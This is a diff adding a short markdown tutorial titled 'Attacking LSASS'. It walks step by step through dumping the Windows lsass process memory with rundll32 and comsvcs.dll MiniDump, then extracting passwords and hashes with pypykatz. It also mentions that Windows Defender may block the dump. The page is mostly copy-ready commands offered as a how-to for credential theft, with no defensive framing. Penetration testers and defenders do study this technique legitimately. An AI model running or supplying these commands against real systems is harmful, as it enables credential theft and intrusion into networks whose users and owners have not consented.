@@ -1,0 +1,64 @@
+---
+title: "Attacking LSASS"
+---
+
+# Introduction
+
+Introduction The lsass service handles all logon and authentication tasks on Windows systems. To dump this data you need administrator rights. Security tools like Windows Defender or firewalls might block the request even if you have permission.
+
+# Steps
+
+### Permission-check
+
+Check Permission First make sure you are running as an admin.
+
+![Image](/images/image-21.png "Image")
+
+### Task-manager
+
+Task Manager Open Task Manager and look for the lsass process. Note that its ID is often hidden or changes quickly so use PowerShell for accuracy.
+
+![Image](/images/image-20.png "Image")
+
+### Powershell
+
+Get Process ID Run this command in PowerShell to find the ID.
+
+```text
+(Get-process lsass).id
+```
+
+Dump Memory Use rundll32 to create a memory dump of the lsass process. Replace the file path with your chosen location. And replace the lsass_id.
+
+```text
+
+rundll32 C:\windows\system32\comsvcs.dll, MiniDump lsass_id C:\PATH\File.dmp full 
+```
+
+#### Pypykatz
+
+Analyze Dump Use Pypykatz to read the dump file and extract passwords or hashes.
+
+```text highlight={1}
+# Use this command to analyze the lsass dump
+pypykatz lsa minidump lsass.dmp
+```
+
+![Image](/images/image-22.png "Image")
+
+### All Commands
+
+<CodeGroup>
+
+```text Commands highlight={1,4,7}
+# Get process ID, because we need it in the next step. 
+(Get-process lsass).id
+
+# Create dump
+rundll32.exe C:\Windows\System32\comsvcs.dll,MiniDump lsass_id C:\dump\lsass.dmp full
+
+# Analyze dump
+pypykatz lsa minidump lsass.dmp
+```
+
+</CodeGroup>
